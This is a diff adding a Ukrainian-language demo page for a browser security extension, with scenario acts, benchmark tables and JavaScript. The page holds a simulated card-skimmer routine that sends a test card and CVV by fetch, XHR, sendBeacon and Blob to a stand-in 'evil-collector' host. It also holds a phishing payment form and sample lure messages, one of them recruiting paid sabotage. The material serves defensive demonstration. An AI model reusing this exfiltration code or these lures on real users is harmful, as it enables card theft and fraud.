+              <button type="button" class="scenario-trigger" id="btnChatBenign">
+                <strong>3. Звичайний покупець (Без загрози)</strong>
+                <span>Нормальне питання про торг і самовивіз — перевірка низького P(threat).</span>
+              </button>
+
+              <button type="button" class="scenario-trigger" id="btnChatCvvInput">
+                <strong>4. Спроба ввести CVV у чат</strong>
+                <span>Вставляє тестову картку + CVV 739 у поле введення для миттєвого показу ChatLivePill.</span>
+              </button>
+            </div>
+          </div>
+        </div>
+      </section>
+
+      <!-- ==================== ACT 5 ==================== -->
+      <section class="act-panel" id="act-5" data-act="5" hidden>
+        <div class="act-header">
+          <div class="act-eyebrow">Акт 5 із 6 · Cross-Origin Payment Phishing</div>
+          <h2 class="act-title">Зупинка фішингового платежу (UnifiedFrictionModal)</h2>
+          <p class="act-subtitle">
+            Сторонній сайт намагається зібрати платіжні реквізити й відправити їх на неакредитований домен
+            <span class="mono">unverified-gateway.sova-demo.invalid</span>.
+          </p>
+        </div>
+
+        <div class="grid-2">
+          <div class="card">
+            <div class="delivery-header" style="background: #f8fafc;">
+              <div>
+                <div style="font-size: 16px; font-weight: 700; color: var(--ink);">Миттєва оплата доступу</div>
+                <div style="font-size: 12.5px; color: var(--ink-muted);">Action: <span class="mono">https://unverified-gateway.sova-demo.invalid/pay</span></div>
+              </div>
+              <div style="font-size: 20px; font-weight: 800; color: var(--ink);">49 ₴</div>
+            </div>
+
+            <form id="act5-form" action="https://unverified-gateway.sova-demo.invalid/pay" method="POST">
+              <div class="field-group">
+                <label for="act5-card">Номер банківської картки</label>
+                <input type="text" id="act5-card" name="cardNumber" autocomplete="cc-number" maxlength="19" placeholder="0000 0000 0000 0000">
+              </div>
+              <div class="field-row">
+                <div class="field-group">
+                  <label for="act5-exp">Термін дії</label>
+                  <input type="text" id="act5-exp" name="cardExpiry" autocomplete="cc-exp" maxlength="5" placeholder="MM/YY">
+                </div>
+                <div class="field-group">
+                  <label for="act5-cvv">CVV2 / CVC2</label>
+                  <input type="password" id="act5-cvv" name="cardCvv" autocomplete="cc-csc" maxlength="3" placeholder="•••">
+                </div>
+              </div>
+
+              <div class="btn-row">
+                <button type="button" class="btn btn-secondary" id="btnAct5Fill">Заповнити тестовою карткою</button>
+                <button type="submit" class="btn btn-primary" id="btnAct5Submit">Оплатити 49 грн</button>
+              </div>
+            </form>
+
+            <div class="result-banner warn" id="act5Fallback">
+              Розширення С.О.В.А. не перехопило відправку (перевірте, що розширення увімкнено для цієї сторінки).
+            </div>
+          </div>
+
+          <aside class="callout-card red">
+            <h3>Що відбувається під час сабміту</h3>
+            <p><span class="mono">FormSubmitInterceptor</span> обчислює сукупний ризик у <span class="mono">FormAnalysisPipeline</span> і зупиняє відправку до переходу на невідомий шлюз.</p>
+            <ul>
+              <li>Спрацьовує детектор <strong>cross-origin form action mismatch</strong> + перевірка Luhn та CVV.</li>
+              <li>Відкривається <strong>UnifiedFrictionModal</strong> у закритому Shadow DOM (<span class="mono">shadowRoot === null</span>).</li>
+              <li>Для обходу потрібно навмисно утримувати кнопку підтвердження <strong>2 секунди</strong> — захист від імпульсивного кліку.</li>
+            </ul>
+          </aside>
+        </div>
+      </section>
+
+      <!-- ==================== ACT 6 ==================== -->
+      <section class="act-panel" id="act-6" data-act="6" hidden>
+        <div class="act-header">
+          <div class="act-eyebrow">Акт 6 із 6 · Evidence &amp; Benchmarks</div>
+          <h2 class="act-title">Доказова база та інженерні метрики</h2>
+          <p class="act-subtitle">
+            Верифіковані результати офлайн-бенчмарків, сліпих когорт та реального профілювання зібраного
+            розширення <span class="mono">.output/chrome-mv3</span> у Chromium 161 (<span class="mono">tests/results/</span>).
+          </p>
+        </div>
+
+        <div class="kpi-grid">
+          <div class="kpi-card">
+            <div class="kpi-label">Клієнтський DLP (v1, 100 кейсів)</div>
+            <div class="kpi-value green">98.2%</div>
+            <div class="kpi-sub">F1 · Precision <strong>96.4%</strong> · Recall <strong>100.0%</strong> · медіана <strong>0.71 мс</strong></div>
+          </div>
+
+          <div class="kpi-card">
+            <div class="kpi-label">Decision 2 (Cohort v2, N=88)</div>
+            <div class="kpi-value accent">87.5%</div>
+            <div class="kpi-sub">F1 · Precision <strong>100.0%</strong> · FPR <strong>0.0%</strong> · ECE <strong>0.0166</strong> · p50 <strong>236 мс</strong></div>
+          </div>
+
+          <div class="kpi-card">
+            <div class="kpi-label">Realistic v2 (500 діалогів)</div>
+            <div class="kpi-value accent">81.7%</div>
+            <div class="kpi-sub">Hybrid F1 (vs <strong>69.2%</strong> Local) · Fleiss' κ = <strong>0.9401</strong></div>
+          </div>
+
+          <div class="kpi-card">
+            <div class="kpi-label">Профілювання Chromium MV3</div>
+            <div class="kpi-value">+0.87 МБ</div>
+            <div class="kpi-sub">RAM (1 вкладка) · SW <strong>0.61 МБ</strong> · старт <strong>78.1 / 82.4 мс</strong></div>
+          </div>
+        </div>
+
+        <div class="grid-2-equal">
+          <div class="card">
+            <h3 class="card-title">Порівняння моделей (Cohort v2 · 100 діалогів, N=88)</h3>
+            <p class="card-desc">Парні вимірювання на замороженій когорті (<span class="mono">McNemar p = 0.0039</span> проти Local-only).</p>
+            <table class="metrics-table">
+              <thead>
+                <tr>
+                  <th>Режим</th>
+                  <th>Precision</th>
+                  <th>Recall</th>
+                  <th>F1</th>
+                  <th>FPR</th>
+                  <th>Exact</th>
+                </tr>
+              </thead>
+              <tbody>
+                <tr>
+                  <td>Local-only</td>
+                  <td>86.7%</td>
+                  <td>72.2%</td>
+                  <td>78.8%</td>
+                  <td>17.6%</td>
+                  <td>55.7%</td>
+                </tr>
+                <tr>
+                  <td>Local + Groq</td>
+                  <td>100.0%</td>
+                  <td>77.8%</td>
+                  <td>87.5%</td>
+                  <td>0.0%</td>
+                  <td>80.7%</td>
+                </tr>
+                <tr class="highlight">
+                  <td>Local + Gemini Decision 2</td>
+                  <td>100.0%</td>
+                  <td>77.8%</td>
+                  <td>87.5%</td>
+                  <td>0.0%</td>
+                  <td>83.0%</td>
+                </tr>
+              </tbody>
+            </table>
+            <p style="font-size: 12px; color: var(--ink-muted); margin: 12px 0 0;">
+              Вартість усього прогону Decision 2 (104 807 input токенів, 0 output): <strong>$0.0105</strong> · p50/p95: <strong>236 / 346 мс</strong>.
+            </p>
+          </div>
+
+          <div class="card">
+            <h3 class="card-title">Реалістичний корпус v2 та системні накладні витрати</h3>
+            <p class="card-desc">Перевірено на суржику, російській, підлітковому та старшому мовленні (<span class="mono">McNemar p = 0.000061</span>).</p>
+            <table class="metrics-table">
+              <thead>
+                <tr>
+                  <th>Експеримент</th>
+                  <th>Local</th>
+                  <th>Hybrid / Result</th>
+                  <th>Ключовий показник</th>
+                </tr>
+              </thead>
+              <tbody>
+                <tr class="highlight">
+                  <td>realistic-v2 (100/500)</td>
+                  <td>F1 69.2%</td>
+                  <td>F1 81.7%</td>
+                  <td>Precision 100.0% · FPR 0.0%</td>
+                </tr>
+                <tr>
+                  <td>DLP v1 (100 кейсів)</td>
+                  <td>—</td>
+                  <td>F1 98.2%</td>
+                  <td>Recall 100.0% · p50 0.71 мс</td>
+                </tr>
+                <tr>
+                  <td>NetShield overhead</td>
+                  <td>fetch +0.173 мс</td>
+                  <td>beacon +0.03 мс</td>
+                  <td>XHR +0.337 мс (200 warm req)</td>
+                </tr>
+                <tr>
+                  <td>Demo E2E у Chromium</td>
+                  <td>5 / 5 PASS</td>
+                  <td>0 / 0 помилок</td>
+                  <td>Closed Shadow DOM verified</td>
+                </tr>
+              </tbody>
+            </table>
+            <p style="font-size: 12px; color: var(--ink-muted); margin: 12px 0 0;">
+              Первинне джерело: <span class="mono">tests/results/{DLP_BENCHMARK,DECISION_VS_GROQ,REALISTIC_V2,BROWSER_PERFORMANCE}_REPORT.md</span>.
+            </p>
+          </div>
+        </div>
+      </section>
+    </div>
+  </main>
+
+  <script>
+    (function () {
+      const TOTAL_STEPS = 6;
+      let currentStep = 1;
+      const visitedSteps = new Set([1]);
+
+      const pills = Array.from(document.querySelectorAll('.step-pill'));
+      const panels = Array.from(document.querySelectorAll('.act-panel'));
+      const btnPrev = document.getElementById('btnPrevAct');
+      const btnNext = document.getElementById('btnNextAct');
+      const progressFill = document.getElementById('progressFill');
+
+      function updateAct2DisarmedCount() {
+        const form = document.getElementById('act2-form');
+        const el = document.getElementById('act2DisarmedCount');
+        if (!form || !el) return;
+        const count = form.querySelectorAll('[data-threat-shield-disarmed="true"]').length;
+        el.textContent = String(count);
+      }
+
+      function showStep(step) {
+        const target = Math.max(1, Math.min(TOTAL_STEPS, Number(step) || 1));
+        currentStep = target;
+        visitedSteps.add(target);
+
+        panels.forEach((panel) => {
+          const isTarget = Number(panel.dataset.act) === target;
+          if (isTarget) {
+            panel.removeAttribute('hidden');
+          } else {
+            panel.setAttribute('hidden', '');
+          }
+        });
+
+        pills.forEach((pill) => {
+          const s = Number(pill.dataset.step);
+          pill.classList.toggle('active', s === target);
+          pill.classList.toggle('completed', visitedSteps.has(s) && s !== target);
+        });
+
+        btnPrev.disabled = target === 1;
+        btnNext.disabled = target === TOTAL_STEPS;
+        progressFill.style.width = `${(target / TOTAL_STEPS) * 100}%`;
+
+        if (target === 2) {
+          setTimeout(updateAct2DisarmedCount, 80);
+          setTimeout(updateAct2DisarmedCount, 300);
+        }
+
+        window.scrollTo({ top: 0, behavior: 'smooth' });
+      }
+
+      pills.forEach((pill) => {
+        pill.addEventListener('click', () => showStep(pill.dataset.step));
+      });
+      btnPrev.addEventListener('click', () => showStep(currentStep - 1));
+      btnNext.addEventListener('click', () => showStep(currentStep + 1));
+
+      // Extension presence badge
+      function setExtBadge(active) {
+        const badge = document.getElementById('showcaseExtBadge');
+        const text = document.getElementById('showcaseExtText');
+        if (!badge || !text) return;
+        badge.classList.toggle('active', active);
+        text.textContent = active ? 'С.О.В.А. активна' : 'Очікування С.О.В.А.';
+      }
+
+      const isLoaded = () => document.documentElement.getAttribute('data-threat-shield-loaded') === 'true';
+      setExtBadge(isLoaded());
+      window.addEventListener('message', (e) => {
+        if (e.data && (e.data.type === 'THREAT_SHIELD_READY' || e.data.type === 'THREAT_SHIELD_PONG')) {
+          setExtBadge(true);
+        }
+      });
+      const loadedObs = new MutationObserver(() => {
+        if (isLoaded()) {
+          setExtBadge(true);
+          loadedObs.disconnect();
+        }
+      });
+      loadedObs.observe(document.documentElement, { attributes: true, attributeFilter: ['data-threat-shield-loaded'] });
+
+      // ===== ACT 1: Calm Security =====
+      document.getElementById('btnAct1Fill').addEventListener('click', () => {
+        const fill = (id, val) => {
+          const input = document.getElementById(id);
+          if (!input) return;
+          input.value = val;
+          input.dispatchEvent(new Event('input', { bubbles: true }));
+          input.dispatchEvent(new Event('change', { bubbles: true }));
+        };
+        fill('act1-name', 'Олена Коваленко');
+        fill('act1-phone', '+380501234567');
+        fill('act1-dob', '1999-05-14');
+        fill('act1-email', 'olena@example.ua');
+      });
+
+      document.getElementById('act1-form').addEventListener('submit', (e) => {
+        e.preventDefault();
+        const res = document.getElementById('act1Result');
+        res.classList.add('visible');
+      });
+
+      // ===== ACT 2: Hidden DOM Traps =====
+      const act2Form = document.getElementById('act2-form');
+      const trapObs = new MutationObserver(() => updateAct2DisarmedCount());
+      trapObs.observe(act2Form, { subtree: true, attributes: true, attributeFilter: ['data-threat-shield-disarmed', 'disabled'] });
+
+      document.getElementById('btnAct2Fill').addEventListener('click', () => {
+        const p = document.getElementById('act2-phone');
+        const n = document.getElementById('act2-name');
+        p.value = '+380671112233';
+        n.value = 'Іван Петренко';
+        p.dispatchEvent(new Event('input', { bubbles: true }));
+        n.dispatchEvent(new Event('input', { bubbles: true }));
+      });
+
+      act2Form.addEventListener('submit', (e) => {
+        e.preventDefault();
+        if (!document.getElementById('sova-shadow-host')) {
+          document.getElementById('act2Fallback').classList.add('visible');
+        }
+      });
+
+      // ===== ACT 3: NetShield Lab =====
+      const EXFIL_URL = 'https://evil-collector.sova-demo.invalid/exfil';
+      const EXFIL_OBJECT = { card: '4149 4991 1234 5674', cvv: '739', source: 'js_skimmer_demo' };
+      const EXFIL_PAYLOAD = JSON.stringify(EXFIL_OBJECT);
+
+      function setTransportStatus(kind, label, cssClass, detail) {
+        const chip = document.getElementById(`status-${kind}`);
+        const det = document.getElementById(`detail-${kind}`);
+        if (chip) {
+          chip.textContent = label;
+          chip.className = `status-chip ${cssClass || ''}`.trim();
+        }
+        if (det && detail) {
+          det.textContent = detail;
+        }
+      }
+
+      async function runExfil(kind) {
+        setTransportStatus(kind, 'Виконується...', '', 'Надсилання тестового пакета...');
+
+        if (kind === 'fetch') {
+          try {
+            await fetch(EXFIL_URL, {
+              method: 'POST',
+              headers: { 'Content-Type': 'application/json' },
+              body: EXFIL_PAYLOAD,
+            });
+            setTransportStatus('fetch', 'Пропущено (200)', 'network', 'Запит не був заблокований');
+          } catch (err) {
+            const msg = String(err && err.message ? err.message : err);
+            if (/S\.O\.V\.A\.|blocked|exfiltration/i.test(msg)) {
+              setTransportStatus('fetch', 'Перехоплено NetShield', 'blocked', 'fetch() відхилено: ' + msg);
+            } else {
+              setTransportStatus('fetch', 'Помилка мережі', 'network', 'Дійшло до мережі / DNS: ' + msg);
+            }
+          }
+          return;
+        }
+
+        if (kind === 'xhr') {
+          try {
+            await new Promise((resolve) => {
+              const xhr = new XMLHttpRequest();
+              xhr.open('POST', EXFIL_URL, true);
+              xhr.setRequestHeader('Content-Type', 'application/json');
+              xhr.onerror = () => resolve('network');
+              xhr.onabort = () => resolve('blocked');
+              xhr.onload = () => resolve('sent');
+              try {
+                xhr.send(EXFIL_PAYLOAD);
+              } catch (err) {
+                const msg = String(err && err.message ? err.message : err);
+                if (/S\.O\.V\.A\.|blocked|exfiltration/i.test(msg)) {
+                  setTransportStatus('xhr', 'Перехоплено NetShield', 'blocked', 'XHR abort(): ' + msg);
+                } else {
+                  setTransportStatus('xhr', 'Помилка мережі', 'network', msg);
+                }
+                resolve('done');
+              }
+            }).then((state) => {
+              if (state === 'blocked') {
+                setTransportStatus('xhr', 'Перехоплено NetShield', 'blocked', 'XHR перервано на рівні send()');
+              } else if (state === 'network') {
+                setTransportStatus('xhr', 'Помилка мережі', 'network', 'XHR не заблоковано до мережевого рівня');
+              } else if (state === 'sent') {
+                setTransportStatus('xhr', 'Пропущено (200)', 'network', 'Запит дійшов до сервера');
+              }
+            });
+          } catch (err) {
+            setTransportStatus('xhr', 'Перехоплено NetShield', 'blocked', String(err && err.message ? err.message : err));
+          }
+          return;
+        }
+
+        if (kind === 'beacon') {
+          const accepted = navigator.sendBeacon(EXFIL_URL, EXFIL_PAYLOAD);
+          if (accepted === false) {
+            setTransportStatus('beacon', 'Перехоплено NetShield', 'blocked', 'navigator.sendBeacon() повернув false');
+          } else {
+            setTransportStatus('beacon', 'Не заблоковано', 'network', 'sendBeacon() поставив запит у чергу');
+          }
+          return;
+        }
+
+        if (kind === 'blob') {
+          const blob = new Blob([EXFIL_PAYLOAD], { type: 'application/json' });
+          let fetchBlocked = false;
+          let fetchMsg = '';
+          try {
+            await fetch(EXFIL_URL, { method: 'POST', body: blob });
+          } catch (err) {
+            fetchMsg = String(err && err.message ? err.message : err);
+            fetchBlocked = /S\.O\.V\.A\.|blocked|exfiltration/i.test(fetchMsg);
+          }
+          const beaconAccepted = navigator.sendBeacon(EXFIL_URL, blob);
+          if (fetchBlocked && beaconAccepted === false) {
+            setTransportStatus('blob', 'Перехоплено NetShield', 'blocked', 'Blob заблоковано у fetch() та sendBeacon()');
+          } else if (fetchBlocked || beaconAccepted === false) {
+            setTransportStatus('blob', 'Заблоковано частково', 'network', `fetchBlocked=${fetchBlocked}, beaconAccepted=${beaconAccepted}`);
+          } else {
+            setTransportStatus('blob', 'Помилка мережі', 'network', 'Не заблоковано: ' + (fetchMsg || 'відправлено'));
+          }
+        }
+      }
+
+      document.querySelectorAll('[data-run-exfil]').forEach((btn) => {
+        btn.addEventListener('click', () => runExfil(btn.getAttribute('data-run-exfil')));
+      });
+
+      document.getElementById('btnRunAllExfil').addEventListener('click', async () => {
+        await runExfil('fetch');
+        await runExfil('xhr');
+        await runExfil('beacon');
+        await runExfil('blob');
+      });
+
+      document.getElementById('btnResetExfil').addEventListener('click', () => {
+        setTransportStatus('fetch', 'Очікує запуску', '', 'Перехоплення Promise-виклику до мережевого стеку');
+        setTransportStatus('xhr', 'Очікує запуску', '', 'Перехоплення open()/send() із WeakMap URL');
+        setTransportStatus('beacon', 'Очікує запуску', '', 'Блокування фонової відправки (повертає false)');
+        setTransportStatus('blob', 'Очікує запуску', '', 'Синхронний трекінг UTF-8 вмісту через Proxy(Blob)');
+      });
+
+      // ===== ACT 4: Hybrid Semantic Cascade Chat =====
+      const chatWindow = document.getElementById('chatWindow');
+      const chatInput = document.getElementById('chatInput');
+
+      function appendChatMessage(text, direction) {
+        const msg = document.createElement('div');
+        msg.className = `msg ${direction === 'sent' ? 'sent' : 'received'}`;
+        msg.setAttribute('data-testid', direction === 'sent' ? 'sent-message' : 'received-message');
+        msg.textContent = text;
+        if (/(https?:\/\/[^\s]+)/.test(text)) {
+          msg.innerHTML = text.replace(
+            /(https?:\/\/[^\s]+)/g,
+            '<a href="$1" target="_blank" rel="noopener noreferrer">$1</a>'
+          );
+        }
+        chatWindow.appendChild(msg);
+        chatWindow.scrollTop = chatWindow.scrollHeight;
+      }
+
+      document.getElementById('btnChatSend').addEventListener('click', () => {
+        const val = chatInput.value.trim();
+        if (!val) return;
+        appendChatMessage(val, 'sent');
+        chatInput.value = '';
+        chatInput.dispatchEvent(new Event('input', { bubbles: true }));
+      });
+
+      chatInput.addEventListener('keydown', (e) => {
+        if (e.key === 'Enter') {
+          e.preventDefault();
+          document.getElementById('btnChatSend').click();
+        }
+      });
+
+      document.getElementById('btnClearChatAct4').addEventListener('click', () => {
+        chatWindow.innerHTML = '<div class="msg received" data-testid="received-message">Доброго дня! Товар ще актуальний?</div>';
+        chatInput.value = '';
+        chatInput.dispatchEvent(new Event('input', { bubbles: true }));
+        window.postMessage({ type: 'THREAT_SHIELD_CLEAR_CONTEXT' }, '*');
+      });
+
+      document.getElementById('btnChatPhishing').addEventListener('click', () => {
+        appendChatMessage(
+          'Я вже оплатив OLX доставку! Перейдіть за посиланням https://olx-secure-pay.sova-demo.invalid/receive, введіть номер картки та тризначний код CVV, щоб отримати кошти.',
+          'received'
+        );
+      });
+
+      document.getElementById('btnChatSabotage').addEventListener('click', () => {
+        appendChatMessage(
+          'Є легкий анонімний підробіток за 1800 USDT на криптогаманець: потрібне фото блокпоста та підпал релейної шафи поруч зі станцією. Пиши в Telegram @kurator_anon.',
+          'received'
+        );
+      });
+
+      document.getElementById('btnChatBenign').addEventListener('click', () => {
+        appendChatMessage(
+          'Підкажіть, будь ласка, чи можливий торг до 17 000 грн при самовивозі завтра біля метро?',
+          'received'
+        );
+      });
+
+      document.getElementById('btnChatCvvInput').addEventListener('click', () => {
+        chatInput.value = '4242 4242 4242 4242 CVV 739';
+        chatInput.focus();
+        chatInput.dispatchEvent(new Event('input', { bubbles: true }));
+        chatInput.dispatchEvent(new Event('change', { bubbles: true }));
+      });
+
+      // ===== ACT 5: Cross-Origin Payment Phishing =====
+      document.getElementById('btnAct5Fill').addEventListener('click', () => {
+        const fill = (id, val) => {
+          const el = document.getElementById(id);
+          if (!el) return;
+          el.value = val;
+          el.dispatchEvent(new Event('input', { bubbles: true }));
+          el.dispatchEvent(new Event('change', { bubbles: true }));
+        };
+        fill('act5-card', '4242 4242 4242 4242');
+        fill('act5-exp', '12/27');
+        fill('act5-cvv', '739');
+      });
+
+      document.getElementById('act5-form').addEventListener('submit', (e) => {
+        e.preventDefault();
+        if (!document.getElementById('sova-shadow-host')) {
+          document.getElementById('act5Fallback').classList.add('visible');
+        }
+      });
+
+      // Ping extension on load
+      window.postMessage({ type: 'THREAT_SHIELD_PING' }, '*');
+    })();
+  </script>
+</body>
+</html>
